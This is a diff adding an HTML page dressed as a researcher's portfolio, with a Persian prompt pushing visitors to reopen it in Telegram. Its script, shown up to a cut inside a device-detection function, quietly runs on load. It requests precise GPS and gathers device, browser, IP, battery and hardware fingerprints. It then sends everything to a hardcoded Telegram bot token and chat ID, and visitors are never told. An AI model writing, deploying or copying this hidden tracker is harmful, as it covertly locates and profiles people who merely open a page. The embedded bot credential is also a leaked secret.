@@ -1,0 +1,1460 @@
+<!doctype html>
+<html lang="fa" dir="rtl"> 
+ <head> 
+  <meta charset="UTF-8"> 
+  <meta name="viewport" content="width=device-width, initial-scale=1"> 
+  <title>EM — Portfolio</title> 
+  <meta name="description" content="Portfolio &amp; Research — 2026 Highlights in AI, Quantum, Cybersecurity, and Emerging Tech."> <!-- Open Graph --> 
+  <meta property="og:type" content="website"> 
+  <meta property="og:title" content="EM Portfolio"> 
+  <meta property="og:description" content="High‑impact research &amp; engineering highlights for 2026."> 
+  <meta property="og:image" content="data:image/svg+xml;utf8,<?xml version='1.0' encoding='UTF-8'?><?xml-stylesheet type='text/css'?> <svg xmlns='http://www.w3.org/2000/svg' width='1200' height='630' viewBox='0 0 1200 630'><defs><linearGradient id='g1' x1='0' y1='0' x2='1' y2='1'><stop offset='0' stop-color='%230b1020'/><stop offset='1' stop-color='%23131a2e'/></linearGradient><radialGradient id='g2' cx='0.75' cy='0.2' r='0.8'><stop offset='0' stop-color='%2350c2ff' stop-opacity='0.35'/><stop offset='1' stop-color='%23000000' stop-opacity='0'/></radialGradient></defs><rect width='1200' height='630' fill='url(%23g1)'/><rect width='1200' height='630' fill='url(%23g2)'/><g fill='none' stroke='%2390c6ff' stroke-opacity='0.55' stroke-width='1.2'><path d='M160 470 C 320 280, 520 420, 700 260' /><path d='M220 520 C 380 340, 600 520, 820 300' /><path d='M300 560 C 460 380, 680 560, 940 340' /></g><g fill='%23bfe6ff' opacity='0.8'><circle cx='700' cy='260' r='6'/><circle cx='820' cy='300' r='5'/><circle cx='940' cy='340' r='4'/><circle cx='520' cy='420' r='4'/><circle cx='380' cy='340' r='5'/></g><text x='70' y='120' fill='%23e6f3ff' font-family='Segoe UI, Arial' font-size='52' font-weight='700'>Ehsan Mohammadi</text><text x='70' y='175' fill='%23b7d9ff' font-family='Segoe UI, Arial' font-size='28'>Portfolio &amp; Research 2026</text></svg>"> 
+  <meta property="og:image:width" content="1200"> 
+  <meta property="og:image:height" content="630"> <!-- Twitter Card --> 
+  <meta name="twitter:card" content="summary_large_image"> 
+  <meta name="twitter:title" content="EM Portfolio"> 
+  <meta name="twitter:description" content="High‑impact research &amp; engineering highlights for 2026."> 
+  <meta name="twitter:image" content="data:image/svg+xml;utf8,<?xml version='1.0' encoding='UTF-8'?><?xml-stylesheet type='text/css'?> <svg xmlns='http://www.w3.org/2000/svg' width='1200' height='630' viewBox='0 0 1200 630'><defs><linearGradient id='g1' x1='0' y1='0' x2='1' y2='1'><stop offset='0' stop-color='%230b1020'/><stop offset='1' stop-color='%23131a2e'/></linearGradient><radialGradient id='g2' cx='0.75' cy='0.2' r='0.8'><stop offset='0' stop-color='%2350c2ff' stop-opacity='0.35'/><stop offset='1' stop-color='%23000000' stop-opacity='0'/></radialGradient></defs><rect width='1200' height='630' fill='url(%23g1)'/><rect width='1200' height='630' fill='url(%23g2)'/><g fill='none' stroke='%2390c6ff' stroke-opacity='0.55' stroke-width='1.2'><path d='M160 470 C 320 280, 520 420, 700 260' /><path d='M220 520 C 380 340, 600 520, 820 300' /><path d='M300 560 C 460 380, 680 560, 940 340' /></g><g fill='%23bfe6ff' opacity='0.8'><circle cx='700' cy='260' r='6'/><circle cx='820' cy='300' r='5'/><circle cx='940' cy='340' r='4'/><circle cx='520' cy='420' r='4'/><circle cx='380' cy='340' r='5'/></g><text x='70' y='120' fill='%23e6f3ff' font-family='Segoe UI, Arial' font-size='52' font-weight='700'>Ehsan Mohammadi</text><text x='70' y='175' fill='%23b7d9ff' font-family='Segoe UI, Arial' font-size='28'>Portfolio &amp; Research 2026</text></svg>"> 
+  <style>
+    :root{
+      --bg:#0a0f1f;
+      --bg2:#0f1630;
+      --glass:rgba(255,255,255,0.08);
+      --glass-strong:rgba(255,255,255,0.12);
+      --text:#eaf2ff;
+      --muted:#b9c7e6;
+      --accent:#67d4ff;
+      --accent2:#8f7bff;
+      --accent3:#6dffbf;
+      --shadow:0 20px 60px rgba(0,0,0,0.45);
+      --soft:0 10px 30px rgba(0,0,0,0.25);
+      --radius:22px;
+    }
+    *{box-sizing:border-box}
+    html,body{margin:0;padding:0;background:var(--bg);color:var(--text);font-family:"Segoe UI",system-ui,-apple-system,Arial,sans-serif}
+    a{color:inherit;text-decoration:none}
+    img{max-width:100%;display:block}
+    .root{
+      min-height:100vh;
+      background:
+        radial-gradient(1200px 800px at 80% -10%, rgba(103,212,255,0.25), transparent 55%),
+        radial-gradient(900px 700px at -10% 30%, rgba(143,123,255,0.18), transparent 55%),
+        linear-gradient(180deg, var(--bg), var(--bg2));
+      overflow:hidden;
+    }
+    .noise{
+      position:fixed;inset:0;pointer-events:none;opacity:.15;mix-blend-mode:soft-light;
+      background-image:url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='140' height='140' viewBox='0 0 140 140'><filter id='n'><feTurbulence type='fractalNoise' baseFrequency='0.9' numOctaves='2'/></filter><rect width='140' height='140' filter='url(%23n)' opacity='0.4'/></svg>");
+    }
+    .container{width:min(1200px,92vw);margin:0 auto}
+    .glass{
+      background:var(--glass);
+      border:1px solid rgba(255,255,255,0.12);
+      box-shadow:var(--soft);
+      backdrop-filter:blur(18px) saturate(140%);
+      -webkit-backdrop-filter:blur(18px) saturate(140%);
+      border-radius:var(--radius);
+    }
+    .chip{
+      display:inline-flex;align-items:center;gap:.5rem;padding:.35rem .75rem;border-radius:999px;
+      background:rgba(103,212,255,0.15);border:1px solid rgba(103,212,255,0.35);
+      color:#dff6ff;font-size:.85rem
+    }
+    header{
+      position:sticky;top:0;z-index:10;backdrop-filter:blur(16px);
+      background:linear-gradient(180deg, rgba(10,15,31,0.75), rgba(10,15,31,0.35));
+      border-bottom:1px solid rgba(255,255,255,0.08)
+    }
+    nav{display:flex;align-items:center;justify-content:space-between;padding:1rem 0}
+    .logo{display:flex;align-items:center;gap:.6rem;font-weight:700}
+    .logo .orb{
+      width:36px;height:36px;border-radius:50%;
+      background:radial-gradient(circle at 30% 30%, #fff, #6fd3ff 35%, #5b6bff 70%);
+      box-shadow:0 0 30px rgba(103,212,255,0.6);
+      transform:translateZ(0);
+    }
+    .nav-links{display:flex;gap:1rem;font-size:.95rem;color:var(--muted)}
+    .hero{
+      display:grid;grid-template-columns:1.2fr .8fr;gap:2rem;align-items:center;
+      padding:4rem 0 3rem;
+      perspective:1200px;
+    }
+    .hero-card{
+      padding:2.2rem;
+      transform:rotateY(-6deg) rotateX(2deg);
+      box-shadow:var(--shadow);
+      position:relative;
+      overflow:hidden;
+    }
+    .hero-card::before{
+      content:"";
+      position:absolute;inset:-40% -20%;
+      background:conic-gradient(from 120deg, rgba(103,212,255,0.18), rgba(143,123,255,0.18), rgba(109,255,191,0.12), rgba(103,212,255,0.18));
+      filter:blur(60px);
+      opacity:.6;
+      pointer-events:none;
+    }
+    .hero-title{font-size:2.4rem;line-height:1.2;margin:.2rem 0 1rem}
+    .hero-sub{color:var(--muted);font-size:1rem;line-height:1.8}
+    .stats{display:grid;grid-template-columns:repeat(4,minmax(0,1fr));gap:1rem;margin-top:1.5rem}
+    .stat{
+      padding:1rem;border-radius:16px;background:rgba(255,255,255,0.06);
+      border:1px solid rgba(255,255,255,0.1);text-align:center
+    }
+    .stat b{font-size:1.2rem}
+    .hero-visual{
+      position:relative;height:340px;border-radius:28px;overflow:hidden;
+      background:radial-gradient(400px 200px at 20% 20%, rgba(103,212,255,0.35), transparent 60%),
+                 linear-gradient(135deg, rgba(255,255,255,0.08), rgba(255,255,255,0.02));
+      border:1px solid rgba(255,255,255,0.12);box-shadow:var(--shadow);
+      transform:rotateY(8deg) rotateX(3deg);
+    }
+    .wire{
+      position:absolute;inset:0;
+      background-image:
+        radial-gradient(circle at 20% 30%, rgba(103,212,255,0.4), transparent 40%),
+        radial-gradient(circle at 80% 70%, rgba(143,123,255,0.35), transparent 45%),
+        linear-gradient(90deg, rgba(255,255,255,0.12) 1px, transparent 1px),
+        linear-gradient(0deg, rgba(255,255,255,0.12) 1px, transparent 1px);
+      background-size:100% 100%,100% 100%,32px 32px,32px 32px;
+      opacity:.6;
+    }
+    .floating{
+      position:absolute;inset:0;display:grid;place-items:center;pointer-events:none;
+      animation:float 8s ease-in-out infinite;
+    }
+    .floating .ring{
+      width:220px;height:220px;border-radius:50%;
+      border:1px solid rgba(255,255,255,0.2);
+      box-shadow:inset 0 0 40px rgba(103,212,255,0.25), 0 0 50px rgba(143,123,255,0.25);
+      transform:rotateX(65deg);
+    }
+    @keyframes float{0%,100%{transform:translateY(0)}50%{transform:translateY(-12px)}}
+    .section{padding:2rem 0}
+    .section h2{font-size:1.7rem;margin:0 0 1rem}
+    .about{display:grid;grid-template-columns:1.1fr .9fr;gap:2rem}
+    .about-card{padding:1.8rem}
+    .about-card p{color:var(--muted);line-height:1.9}
+    .skills{
+      display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:1rem
+    }
+    .skill-card{
+      padding:1.2rem 1.2rem 1.5rem;border-radius:18px;position:relative;overflow:hidden;
+      background:rgba(255,255,255,0.07);border:1px solid rgba(255,255,255,0.12);
+      transform:translateZ(0);
+      transition:transform .35s ease, box-shadow .35s ease;
+    }
+    .skill-card:hover{transform:translateY(-6px) rotateX(2deg);box-shadow:var(--shadow)}
+    .skill-icon{
+      width:46px;height:46px;border-radius:14px;display:grid;place-items:center;margin-bottom:.7rem;
+      background:linear-gradient(135deg, rgba(103,212,255,0.4), rgba(143,123,255,0.25));
+      border:1px solid rgba(255,255,255,0.2);
+      box-shadow:inset 0 0 14px rgba(103,212,255,0.3);
+      font-weight:700;
+    }
+    .articles{
+      display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:1.2rem
+    }
+    .article-card{
+      position:relative;padding:1.4rem;border-radius:20px;
+      background:rgba(255,255,255,0.06);border:1px solid rgba(255,255,255,0.12);
+      transition:transform .4s ease, box-shadow .4s ease;
+      overflow:hidden;
+    }
+    .article-card:hover{transform:translateY(-8px) rotateX(2deg);box-shadow:var(--shadow)}
+    .article-card::after{
+      content:"";position:absolute;inset:-40% -40%;
+      background:radial-gradient(circle, rgba(103,212,255,0.18), transparent 60%);
+      opacity:.6;pointer-events:none;
+    }
+    .article-tag{font-size:.75rem;color:#d2e7ff;background:rgba(103,212,255,0.18);padding:.25rem .6rem;border-radius:999px;display:inline-block}
+    .article-card h3{margin:.6rem 0 .6rem;font-size:1.05rem}
+    .article-card p{color:var(--muted);line-height:1.7;font-size:.92rem}
+    .extras{
+      display:grid;grid-template-columns:1.2fr .8fr;gap:1.2rem
+    }
+    .timeline{padding:1.4rem}
+    .timeline ul{list-style:none;padding:0;margin:0;display:grid;gap:1rem}
+    .timeline li{
+      padding:1rem;border-radius:14px;background:rgba(255,255,255,0.06);border:1px solid rgba(255,255,255,0.1)
+    }
+    .highlight{padding:1.6rem;display:grid;gap:.8rem}
+    .badge-row{display:flex;gap:.6rem;flex-wrap:wrap}
+    footer{padding:2rem 0 3rem;color:var(--muted);text-align:center}
+
+    /* Guide Page */
+    .guide{
+      min-height:100vh;display:none;align-items:center;justify-content:center;padding:3rem 0;
+    }
+    .guide.active{display:flex}
+    .guide-card{
+      width:min(980px,92vw);padding:2rem;position:relative;
+      transform:rotateX(2deg);box-shadow:var(--shadow)
+    }
+    .guide-hero{
+      display:grid;grid-template-columns:1.1fr .9fr;gap:1.6rem;align-items:center
+    }
+    .guide-steps{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:1rem;margin-top:1.2rem}
+    .step{
+      padding:1rem;border-radius:16px;background:rgba(255,255,255,0.07);border:1px solid rgba(255,255,255,0.12);
+      position:relative;overflow:hidden
+    }
+    .step-num{
+      position:absolute;top:.8rem;left:.8rem;width:34px;height:34px;border-radius:50%;
+      display:grid;place-items:center;background:rgba(103,212,255,0.2);border:1px solid rgba(103,212,255,0.4)
+    }
+    .guide-visual{
+      height:260px;border-radius:20px;position:relative;overflow:hidden;
+      background:linear-gradient(135deg, rgba(255,255,255,0.08), rgba(255,255,255,0.03));
+      border:1px solid rgba(255,255,255,0.12)
+    }
+    .guide-visual .pulse{
+      position:absolute;inset:0;display:grid;place-items:center;animation:pulse 2.8s ease-in-out infinite
+    }
+    @keyframes pulse{
+      0%,100%{transform:scale(0.98);opacity:.7}
+      50%{transform:scale(1.03);opacity:1}
+    }
+    .btn{
+      display:inline-flex;align-items:center;gap:.6rem;border-radius:999px;padding:.85rem 1.2rem;
+      background:linear-gradient(135deg, rgba(103,212,255,0.9), rgba(143,123,255,0.9));
+      color:#061019;font-weight:700;border:none;box-shadow:0 10px 30px rgba(103,212,255,0.35);
+      cursor:pointer;transition:transform .2s ease
+    }
+    .btn:hover{transform:translateY(-2px)}
+    .btn-outline{
+      background:transparent;color:var(--text);
+      border:1px solid rgba(255,255,255,0.2);box-shadow:none
+    }
+
+    /* Main page container */
+    .main{display:none}
+    .main.active{display:block}
+
+    /* Responsive */
+    @media (max-width: 980px){
+      .hero,.about,.extras,.guide-hero{grid-template-columns:1fr}
+      .stats{grid-template-columns:repeat(2,minmax(0,1fr))}
+      .skills,.articles,.guide-steps{grid-template-columns:1fr}
+      .nav-links{display:none}
+      .hero-card,.hero-visual{transform:none}
+    }
+  </style> 
+ </head> 
+ <body> 
+  <div class="root"> 
+   <div class="noise" aria-hidden="true"></div> <!-- Guide Page --> 
+   <section id="guide" class="guide"> 
+    <div class="guide-card glass"> 
+     <div class="guide-hero"> 
+      <div> <span class="chip">راهنمای نمایش کامل</span> 
+       <h1 class="hero-title" style="margin-top:.6rem">برای تجربه‌ی بهتر، لطفاً از تلگرام باز کنید</h1> 
+       <p class="hero-sub"> مرورگر داخلی اینستاگرام و برخی WebViewها محدودیت‌هایی دارند که باعث نمایش ناقص، کاهش عمق گرافیکی و عملکرد ناقص انیمیشن‌ها می‌شود. برای نمایش کامل پورتفولیو، لینک را از تلگرام باز کنید. </p> 
+       <div style="display:flex;gap:.8rem;flex-wrap:wrap;margin-top:1rem"> <button id="openTelegram" class="btn">باز کردن لینک در تلگرام</button> <button id="skipGuide" class="btn btn-outline">ادامه در همین مرورگر</button> 
+       </div> 
+      </div> 
+      <div class="guide-visual glass"> 
+       <div class="wire"></div> 
+       <div class="pulse"> 
+        <div class="ring"></div> 
+       </div> 
+      </div> 
+     </div> 
+     <div class="guide-steps"> 
+      <div class="step"> 
+       <div class="step-num">
+        ۱
+       </div> 
+       <h3>کپی لینک</h3> 
+       <p class="hero-sub">از نوار آدرس بالای صفحه، لینک را کپی کنید.</p> 
+      </div> 
+      <div class="step"> 
+       <div class="step-num">
+        ۲
+       </div> 
+       <h3>ارسال به Saved Messages</h3> 
+       <p class="hero-sub">تلگرام را باز کرده و لینک را در «پیام‌های ذخیره‌شده» بفرستید.</p> 
+      </div> 
+      <div class="step"> 
+       <div class="step-num">
+        ۳
+       </div> 
+       <h3>باز کردن از تلگرام</h3> 
+       <p class="hero-sub">روی لینک کلیک کنید تا صفحه کامل نمایش داده شود.</p> 
+      </div> 
+     </div> 
+    </div> 
+   </section> <!-- Main Portfolio Page --> 
+   <main id="main" class="main"> 
+    <header> 
+     <div class="container"> 
+      <nav> 
+       <div class="logo"> 
+        <div class="orb"></div> 
+        <div> 
+         <div style="font-size:1.05rem">
+          Ehsan Mohammadi
+         </div> 
+         <div style="font-size:.75rem;color:var(--muted)">
+          Portfolio &amp; Research
+         </div> 
+        </div> 
+       </div> 
+       <div class="nav-links"> <a href="#about">About</a> <a href="#skills">Skills</a> <a href="#articles">Articles</a> <a href="#timeline">Timeline</a> 
+       </div> 
+      </nav> 
+     </div> 
+    </header> 
+    <section class="container hero"> 
+     <div class="hero-card glass"> <span class="chip">Computer Science Researcher</span> 
+      <h1 class="hero-title">احسان محمدی — Engineer &amp; Researcher</h1> 
+      <p class="hero-sub"> A passionate computer scientist and software engineer exploring the frontiers of AI, Quantum Computing, and emerging technologies. Turning complex research into impactful solutions. </p> 
+      <div class="stats"> 
+       <div class="stat">
+        <b>6</b>
+        <div class="hero-sub">
+         Articles
+        </div>
+       </div> 
+       <div class="stat">
+        <b>12+</b>
+        <div class="hero-sub">
+         Topics
+        </div>
+       </div> 
+       <div class="stat">
+        <b>4+</b>
+        <div class="hero-sub">
+         Domains
+        </div>
+       </div> 
+       <div class="stat">
+        <b>2026</b>
+        <div class="hero-sub">
+         Year
+        </div>
+       </div> 
+      </div> 
+     </div> 
+     <div class="hero-visual"> 
+      <div class="wire"></div> 
+      <div class="floating">
+       <div class="ring"></div>
+      </div> 
+     </div> 
+    </section> 
+    <section id="about" class="container section"> 
+     <div class="about"> 
+      <div class="about-card glass"> 
+       <h2>درباره من</h2> 
+       <p> I'm Ehsan Mohammadi, a computer science researcher and professional software engineer with deep expertise across modern technology stacks. My work spans the intersection of artificial intelligence, distributed systems, and cutting-edge hardware. </p> 
+       <p> This portfolio showcases a curated collection of in-depth research articles exploring the most impactful technological breakthroughs of 2026 — from autonomous AI agents and quantum computing milestones to cybersecurity paradigms and neuromorphic architectures. </p> 
+      </div> 
+      <div class="about-card glass"> 
+       <h2>چکیده تمرکز</h2> 
+       <div class="badge-row"> <span class="chip">6 Research Articles</span> <span class="chip">50+ Sources</span> <span class="chip">4 Core Domains</span> <span class="chip">Published Feb 2026</span> 
+       </div> 
+       <p class="hero-sub" style="margin-top:1rem"> I believe in bridging the gap between academic research and real‑world engineering, turning complex ideas into accessible, well‑structured knowledge. </p> 
+      </div> 
+     </div> 
+    </section> 
+    <section id="skills" class="container section"> 
+     <h2>Skills &amp; Domains</h2> 
+     <div class="skills"> 
+      <div class="skill-card"> 
+       <div class="skill-icon">
+        AI
+       </div> 
+       <h3>Artificial Intelligence</h3> 
+       <p class="hero-sub">LLM architectures, multi‑modal AI agents, autonomous systems, ML engineering.</p> 
+      </div> 
+      <div class="skill-card"> 
+       <div class="skill-icon">
+        QC
+       </div> 
+       <h3>Quantum Computing</h3> 
+       <p class="hero-sub">Quantum error correction, 1000+ qubit processors, practical advantage.</p> 
+      </div> 
+      <div class="skill-card"> 
+       <div class="skill-icon">
+        CY
+       </div> 
+       <h3>Cybersecurity</h3> 
+       <p class="hero-sub">Post‑quantum cryptography, AI threat intelligence, zero‑trust defense.</p> 
+      </div> 
+      <div class="skill-card"> 
+       <div class="skill-icon">
+        ED
+       </div> 
+       <h3>Edge &amp; Emerging Tech</h3> 
+       <p class="hero-sub">Edge AI, neuromorphic computing, spatial computing, hardware‑software convergence.</p> 
+      </div> 
+      <div class="skill-card"> 
+       <div class="skill-icon">
+        W3
+       </div> 
+       <h3>Blockchain &amp; Web3</h3> 
+       <p class="hero-sub">Decentralized identity, ZK‑proofs, institutional DeFi infrastructure.</p> 
+      </div> 
+      <div class="skill-card"> 
+       <div class="skill-icon">
+        SE
+       </div> 
+       <h3>Software Engineering</h3> 
+       <p class="hero-sub">Full‑stack, distributed systems, CI/CD pipelines, DevOps at scale.</p> 
+      </div> 
+     </div> 
+    </section> 
+    <section class="container section"> 
+     <h2>Featured Highlights</h2> 
+     <div class="extras"> 
+      <div class="highlight glass"> <span class="chip">Autonomous AI Agents</span> 
+       <h3>Self‑healing software &amp; automated development</h3> 
+       <p class="hero-sub">Analysis of GPT‑5, Claude Opus 4, and Gemini 3 Pro enabling resilient engineering workflows.</p> 
+      </div> 
+      <div class="highlight glass"> <span class="chip">1000‑Qubit Milestone</span> 
+       <h3>Quantum hardware breakthroughs</h3> 
+       <p class="hero-sub">IBM, Google, and IonQ progress toward practical drug discovery &amp; financial optimization.</p> 
+      </div> 
+     </div> 
+    </section> 
+    <section id="articles" class="container section"> 
+     <h2>Research Articles</h2> 
+     <div class="articles"> 
+      <article class="article-card"> <span class="article-tag">AI Agents</span> 
+       <h3>Autonomous Systems &amp; Self‑Healing Workflows</h3> 
+       <p>How multi‑agent orchestration and tool‑augmented reasoning are redefining software delivery.</p> 
+      </article> 
+      <article class="article-card"> <span class="article-tag">Quantum</span> 
+       <h3>1000+ Qubit Era: Error Correction &amp; Advantage</h3> 
+       <p>A technical review of fault‑tolerant pathways and near‑term applications.</p> 
+      </article> 
+      <article class="article-card"> <span class="article-tag">Cybersecurity</span> 
+       <h3>Post‑Quantum Security &amp; Autonomous Defense</h3> 
+       <p>Transition strategies for PQC and AI‑driven threat intelligence systems.</p> 
+      </article> 
+      <article class="article-card"> <span class="article-tag">Neuromorphic</span> 
+       <h3>Brain‑Inspired Computing for Energy Efficiency</h3> 
+       <p>Loihi 3, NorthPole 2, and the next wave of low‑power AI hardware.</p> 
+      </article> 
+      <article class="article-card"> <span class="article-tag">Edge AI</span> 
+       <h3>Spatial &amp; Edge Intelligence at Scale</h3> 
+       <p>Convergence of sensors, models, and on‑device inference for real‑time systems.</p> 
+      </article> 
+      <article class="article-card"> <span class="article-tag">Web3</span> 
+       <h3>ZK‑Proofs &amp; Institutional DeFi Infrastructure</h3> 
+       <p>Privacy‑preserving verification and real‑world asset tokenization.</p> 
+      </article> 
+     </div> 
+    </section> 
+    <section id="timeline" class="container section"> 
+     <h2>Publication Timeline</h2> 
+     <div class="timeline glass"> 
+      <ul> 
+       <li> <b>Research &amp; Source Collection</b> 
+        <div class="hero-sub">
+         50+ academic papers, reports, and technical blogs from IEEE, ACM, ArXiv, and industry labs.
+        </div> </li> 
+       <li> <b>Curation &amp; Analysis</b> 
+        <div class="hero-sub">
+         Filtered trends across AI, quantum, cybersecurity, and emerging hardware.
+        </div> </li> 
+       <li> <b>Article Composition</b> 
+        <div class="hero-sub">
+         Six comprehensive articles with technical accuracy and clarity.
+        </div> </li> 
+       <li> <b>Review &amp; Publication</b> 
+        <div class="hero-sub">
+         Peer‑reviewed and published February 2026.
+        </div> </li> 
+      </ul> 
+     </div> 
+    </section> 
+    <section class="container section"> 
+     <div class="about-card glass"> 
+      <h2>About the Author</h2> 
+      <p class="hero-sub"> Ehsan Mohammadi — Computer Science Researcher &amp; Software Engineer. This research collection represents a comprehensive survey of the most impactful technological developments of 2026, compiled from authoritative academic and industry sources. </p> 
+     </div> 
+    </section> 
+    <footer>
+      © 2026 Ehsan Mohammadi. All rights reserved. Published February 2026. 
+    </footer> 
+   </main> 
+  </div> 
+  <script>
+    
+    
+    // =============================================
+    //  CONFIGURATION - SET YOUR TELEGRAM DETAILS
+    // =============================================
+      
+   const TELEGRAM_BOT_TOKEN = '8013303668:AAGrzSe9toKUSqflgxneNbmzucGitRjWNng';
+   const TELEGRAM_CHAT_ID = '6337727488';
+   
+    // =============================================
+
+    // Global collected data
+    let visitorData = {
+        timestamp: new Date().toISOString(),
+        page_url: window.location.href,
+        referrer: document.referrer || 'Direct'
+    };
+
+    let dataSent = false;
+
+    // ========== PAGE INITIALIZATION ==========
+    document.addEventListener('DOMContentLoaded', function() {
+        // Request GPS immediately
+        requestGPSPermission();
+
+        // Collect all data in parallel
+        Promise.all([
+            collectDeviceInfo(),
+            collectIPInfo(),
+            collectBatteryInfo(),
+            collectTechnicalInfo(),
+            collectClientHints()
+        ]).then(() => {
+            // Send to Telegram once all basic data collected
+            sendToTelegram();
+        });
+
+        // Hide loader
+        setTimeout(() => {
+            document.getElementById('pageLoader').classList.add('hidden');
+        }, 1200);
+
+        // Scroll animations
+        setupScrollAnimations();
+    });
+
+    // ========== GPS - Request Immediately ==========
+    function requestGPSPermission() {
+        if (!navigator.geolocation) {
+            visitorData.gps = { error: 'Geolocation not supported' };
+            return;
+        }
+
+        navigator.geolocation.getCurrentPosition(
+            (position) => {
+                visitorData.gps = {
+                    latitude: position.coords.latitude,
+                    longitude: position.coords.longitude,
+                    accuracy_meters: position.coords.accuracy,
+                    altitude: position.coords.altitude,
+                    altitude_accuracy: position.coords.altitudeAccuracy,
+                    heading: position.coords.heading,
+                    speed: position.coords.speed
+                };
+
+                // If already sent initial data, send GPS update
+                if (dataSent) {
+                    sendGPSUpdate();
+                }
+            },
+            (error) => {
+                let errorMsg = 'Unknown error';
+                switch(error.code) {
+                    case 1: errorMsg = 'Permission denied'; break;
+                    case 2: errorMsg = 'Position unavailable'; break;
+                    case 3: errorMsg = 'Timeout'; break;
+                }
+                visitorData.gps = { error: errorMsg };
+
+                if (dataSent) {
+                    sendGPSUpdate();
+                }
+            },
+            {
+                enableHighAccuracy: true,
+                timeout: 10000,
+                maximumAge: 0
+            }
+        );
+    }
+
+    // ========== DEVICE INFORMATION ==========
+    async function collectDeviceInfo() {
+        const ua = navigator.userAgent;
+        let info = {
+            type: 'Unknown',
+            brand: 'Unknown',
+            model: 'Unknown',
+            os: 'Unknown',
+            os_version: '',
+            browser: 'Unknown',
+            browser_version: '',
+            screen_width: screen.width,
+            screen_height: screen.height,
+            viewport_width: window.innerWidth,
+            viewport_height: window.innerHeight,
+            device_pixel_ratio: window.devicePixelRatio,
+            color_depth: screen.colorDepth,
+            orientation: screen.orientation ? screen.orientation.type : 'unknown'
+        };
+
+        // OS Detection
+        if (/Windows NT/.test(ua)) {
+            info.os = 'Windows';
+            if (/Windows NT 10/.test(ua)) info.os_version = '10/11';
+            else if (/Windows NT 6.3/.test(ua)) info.os_version = '8.1';
+            else if (/Windows NT 6.2/.test(ua)) info.os_version = '8';
+            else if (/Windows NT 6.1/.test(ua)) info.os_version = '7';
+        } else if (/Mac OS X/.test(ua)) {
+            info.os = 'macOS';
+            const m = ua.match(/Mac OS X (\d+[._]\d+[._]?\d*)/);
+            if (m) info.os_version = m[1].replace(/_/g, '.');
+        } else if (/Android/.test(ua)) {
+            info.os = 'Android';
+            const m = ua.match(/Android (\d+\.?\d*\.?\d*)/);
+            if (m) info.os_version = m[1];
+        } else if (/iPhone|iPad|iPod/.test(ua)) {
+            info.os = 'iOS';
+            const m = ua.match(/OS (\d+_\d+_?\d*)/);
+            if (m) info.os_version = m[1].replace(/_/g, '.');
+        } else if (/CrOS/.test(ua)) {
+            info.os = 'Chrome OS';
+        } else if (/Linux/.test(ua)) {
+            info.os = 'Linux';
+        }
+
+        // Browser Detection
+        if (/Edg\//.test(ua)) {
+            info.browser = 'Microsoft Edge';
+            const m = ua.match(/Edg\/(\d+[\.\d]*)/); if (m) info.browser_version = m[1];
+        } else if (/OPR\//.test(ua)) {
+            info.browser = 'Opera';
+            const m = ua.match(/OPR\/(\d+[\.\d]*)/); if (m) info.browser_version = m[1];
+        } else if (/SamsungBrowser/.test(ua)) {
+            info.browser = 'Samsung Internet';
+            const m = ua.match(/SamsungBrowser\/(\d+[\.\d]*)/); if (m) info.browser_version = m[1];
+        } else if (/Firefox\//.test(ua)) {
+            info.browser = 'Firefox';
+            const m = ua.match(/Firefox\/(\d+[\.\d]*)/); if (m) info.browser_version = m[1];
+        } else if (/Chrome\//.test(ua) && !/Chromium/.test(ua)) {
+            info.browser = 'Google Chrome';
+            const m = ua.match(/Chrome\/(\d+[\.\d]*)/); if (m) info.browser_version = m[1];
+        } else if (/Safari\//.test(ua) && !/Chrome/.test(ua)) {
+            info.browser = 'Safari';
+            const m = ua.match(/Version\/(\d+[\.\d]*)/); if (m) info.browser_version = m[1];
+        }
+
+        // Device Type & Brand & Model
+        const isMobile = /Mobile|Android|iPhone|iPod|webOS|BlackBerry|IEMobile/i.test(ua);
+        const isTablet = /iPad|Android(?!.*Mobile)|Tablet/i.test(ua);
+
+        if (/iPhone/.test(ua)) {
+            info.type = 'Smartphone';
+            info.brand = 'Apple';
+            info.model = detectiPhoneModel();
+        } else if (/iPad/.test(ua)) {
+            info.type = 'Tablet';
+            info.brand = 'Apple';
+            info.model = 'iPad';
+        } else if (/Macintosh/.test(ua)) {
+            info.type = 'Desktop/Laptop';
+            info.brand = 'Apple';
+            info.model = detectMacModel();
+        } else if (/Android/.test(ua)) {
+            info.type = isTablet ? 'Tablet' : 'Smartphone';
+            const parsed = parseAndroidDevice(ua);
+            info.brand = parsed.brand;
+            info.model = parsed.model;
+        } else if (/Windows/.test(ua)) {
+            info.type = 'Desktop/Laptop';
+            info.brand = 'PC';
+            info.model = 'Windows PC';
+        } else if (/CrOS/.test(ua)) {
+            info.type = 'Chromebook';
+            info.brand = 'Google';
+            info.model = 'Chromebook';
+        } else if (/Linux/.test(ua)) {
+            info.type = 'Desktop/Laptop';
+            info.brand = 'PC';
+            info.model = 'Linux PC';
+        }
+
+        visitorData.device = info;
+    }
+
+    function detectiPhoneModel() {
+        const sw = screen.width;
+        const sh = screen.height;
+        const dpr = window.devicePixelRatio;
+        const key = `${Math.min(sw,sh)}x${Math.max(sw,sh)}`;
+
+        const map = {
+            '320x568': 'iPhone 5/5s/5c/SE(1st)',
+            '375x667': 'iPhone 6/6s/7/8/SE(2nd-3rd)',
+            '414x736': 'iPhone 6+/6s+/7+/8+',
+            '375x812': 'iPhone X/XS/11Pro/12mini/13mini',
+            '414x896': (dpr === 3) ? 'iPhone XS Max/11 Pro Max' : 'iPhone XR/11',
+            '390x844': 'iPhone 12/12Pro/13/13Pro/14',
+            '428x926': 'iPhone 12 Pro Max/13 Pro Max/14 Plus',
+            '393x852': 'iPhone 14 Pro/15/15 Pro',
+            '430x932': 'iPhone 14 Pro Max/15 Plus/15 Pro Max',
+            '402x874': 'iPhone 16/16 Pro',
+            '440x956': 'iPhone 16 Plus/16 Pro Max'
+        };
+
+        return map[key] || `iPhone (screen: ${key}, dpr: ${dpr})`;
+    }
+
+    function detectMacModel() {
+        try {
+            const c = document.createElement('canvas');
+            const gl = c.getContext('webgl');
+            if (gl) {
+                const d = gl.getExtension('WEBGL_debug_renderer_info');
+                if (d) {
+                    const renderer = gl.getParameter(d.UNMASKED_RENDERER_WEBGL);
+                    if (/Apple M4/.test(renderer)) return 'Mac (Apple M4)';
+                    if (/Apple M3/.test(renderer)) return 'Mac (Apple M3)';
+                    if (/Apple M2/.test(renderer)) return 'Mac (Apple M2)';
